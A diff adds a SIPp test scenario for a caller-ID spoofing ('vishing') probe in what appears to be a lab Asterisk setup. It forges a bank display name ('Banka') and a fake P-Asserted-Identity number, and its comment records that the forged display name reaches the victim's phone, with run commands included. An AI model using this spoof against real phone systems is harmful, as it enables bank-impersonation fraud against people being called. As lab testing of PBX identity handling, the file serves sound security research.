@@ -1,0 +1,174 @@
+<?xml version="1.0" encoding="ISO-8859-1" ?>
+<!DOCTYPE scenario SYSTEM "sipp.dtd">
+
+<!-- ================================================================
+     Caller ID spoofing / vishing probe.
+
+     Identical call flow to proxy.xml (proven to work against a
+     registered victim) - only the identity headers differ.
+
+     Why the From *URI* user part stays "3002": Asterisk uses it to map
+     the request to the right endpoint/auth challenge (see proxy.xml's
+     own comment) - changing it breaks authentication entirely, since
+     there is no IP-based "identify" section in this lab's pjsip.conf.
+     The spoof instead lives in two places a real softphone UI actually
+     reads:
+       - the From *display name* ("Banka", not "spit-attacker")
+       - a separate P-Asserted-Identity header with a fully fake
+         number (0800123456) and display name
+
+     Verified behaviour (2026-12-04, via "pjsip set logger on" +
+     grep of /var/log/asterisk/calls, both the inbound request this
+     scenario sends and the outbound INVITE Asterisk relays to the
+     victim's registered softphone):
+       - The forged From *display name* ("Banka") IS forwarded
+         unchanged to the victim - Asterisk applies no rewrite here,
+         so it's a true, working spoof against whatever the victim's
+         phone displays as caller name.
+       - P-Asserted-Identity is NOT forwarded - it's present in what
+         the attacker sends but absent from the INVITE Asterisk sends
+         on to the victim. Cause: pjsip.conf sets no
+         trust_id_inbound=yes on endpoint 3002, so it defaults to "no"
+         and Asterisk does not treat identity asserted by this
+         (untrusted) endpoint as trustworthy enough to relay. This is
+         the opposite of what an earlier version of this comment
+         assumed (that nothing in this lab's config touches identity
+         headers) - trust_id_inbound's default alone is enough to
+         block it, with no explicit strip/rewrite logic needed.
+
+     Mechanical verification (no victim softphone needed - confirms
+     Asterisk forwards the spoofed From display name, and separately
+     that it does NOT forward P-Asserted-Identity, while auth still
+     succeeds with the forged identity):
+       docker exec pbx asterisk -rx "pjsip set logger on"
+       (run this scenario)
+       docker exec pbx grep -B2 -A8 "P-Asserted-Identity" /var/log/asterisk/calls | tail -40
+       docker exec pbx asterisk -rx "pjsip set logger off"
+
+     Visual verification (needs victim 3000 registered on a real
+     softphone - MicroSIP/PhonerLite - to see + screenshot the spoofed
+     name while it rings):
+       docker exec attacker sipp \
+         -sf /scenarios/callerid-spoof.xml 172.28.0.10:5061 -t ln \
+         -tls_cert /scenarios/attacker.crt -tls_key /scenarios/attacker.key \
+         -s 3000 -au 3002 -ap 3002ab -m 1 -trace_err
+
+     -s 3000      = victim (who we call)
+     -au/-ap      = attacker's real account (must stay 3002)
+     ================================================================ -->
+
+<scenario name="Caller ID spoofing / vishing probe">
+
+  <send retrans="500">
+    <![CDATA[
+
+      INVITE sip:[service]@[remote_ip]:[remote_port] SIP/2.0
+      Via: SIP/2.0/[transport] [local_ip]:[local_port];branch=[branch]
+      Max-Forwards: 70
+      From: "Banka" <sip:3002@[local_ip]:[local_port]>;tag=[call_number]
+      To: <sip:[service]@[remote_ip]:[remote_port]>
+      Call-ID: [call_id]
+      CSeq: 1 INVITE
+      Contact: <sip:3002@[local_ip]:[local_port];transport=[transport]>
+      P-Asserted-Identity: "Banka - oddeleni bezpecnosti" <sip:0800123456@[local_ip]>
+      Subject: MKZO caller-ID spoofing probe
+      Content-Type: application/sdp
+      Content-Length: [len]
+
+      v=0
+      o=spit 53655765 2353687637 IN IP[local_ip_type] [local_ip]
+      s=-
+      c=IN IP[media_ip_type] [media_ip]
+      t=0 0
+      m=audio [media_port] RTP/AVP 8
+      a=rtpmap:8 PCMA/8000
+
+    ]]>
+  </send>
+
+  <recv response="100" optional="true" />
+  <recv response="401" auth="true" />
+
+  <send>
+    <![CDATA[
+
+      ACK sip:[service]@[remote_ip]:[remote_port] SIP/2.0
+      Via: SIP/2.0/[transport] [local_ip]:[local_port];branch=[branch]
+      Max-Forwards: 70
+      From: "Banka" <sip:3002@[local_ip]:[local_port]>;tag=[call_number]
+      To: <sip:[service]@[remote_ip]:[remote_port]>[peer_tag_param]
+      Call-ID: [call_id]
+      CSeq: 1 ACK
+      Content-Length: 0
+
+    ]]>
+  </send>
+
+  <send retrans="500">
+    <![CDATA[
+
+      INVITE sip:[service]@[remote_ip]:[remote_port] SIP/2.0
+      Via: SIP/2.0/[transport] [local_ip]:[local_port];branch=[branch]
+      Max-Forwards: 70
+      From: "Banka" <sip:3002@[local_ip]:[local_port]>;tag=[call_number]
+      To: <sip:[service]@[remote_ip]:[remote_port]>
+      Call-ID: [call_id]
+      CSeq: 2 INVITE
+      [authentication]
+      Contact: <sip:3002@[local_ip]:[local_port];transport=[transport]>
+      P-Asserted-Identity: "Banka - oddeleni bezpecnosti" <sip:0800123456@[local_ip]>
+      Subject: MKZO caller-ID spoofing probe
+      Content-Type: application/sdp
+      Content-Length: [len]
+
+      v=0
+      o=spit 53655765 2353687637 IN IP[local_ip_type] [local_ip]
+      s=-
+      c=IN IP[media_ip_type] [media_ip]
+      t=0 0
+      m=audio [media_port] RTP/AVP 8
+      a=rtpmap:8 PCMA/8000
+
+    ]]>
+  </send>
+
+  <recv response="100" optional="true" />
+  <recv response="180" optional="true" />
+  <recv response="183" optional="true" />
+  <recv response="200" rtd="true" />
+
+  <send>
+    <![CDATA[
+
+      ACK sip:[service]@[remote_ip]:[remote_port] SIP/2.0
+      Via: SIP/2.0/[transport] [local_ip]:[local_port];branch=[branch]
+      Max-Forwards: 70
+      From: "Banka" <sip:3002@[local_ip]:[local_port]>;tag=[call_number]
+      To: <sip:[service]@[remote_ip]:[remote_port]>[peer_tag_param]
+      Call-ID: [call_id]
+      CSeq: 2 ACK
+      Content-Length: 0
+
+    ]]>
+  </send>
+
+  <pause milliseconds="4000" />
+
+  <send retrans="500">
+    <![CDATA[
+
+      BYE sip:[service]@[remote_ip]:[remote_port] SIP/2.0
+      Via: SIP/2.0/[transport] [local_ip]:[local_port];branch=[branch]
+      Max-Forwards: 70
+      From: "Banka" <sip:3002@[local_ip]:[local_port]>;tag=[call_number]
+      To: <sip:[service]@[remote_ip]:[remote_port]>[peer_tag_param]
+      Call-ID: [call_id]
+      CSeq: 3 BYE
+      Content-Length: 0
+
+    ]]>
+  </send>
+
+  <recv response="200" crlf="true" />
+
+</scenario>
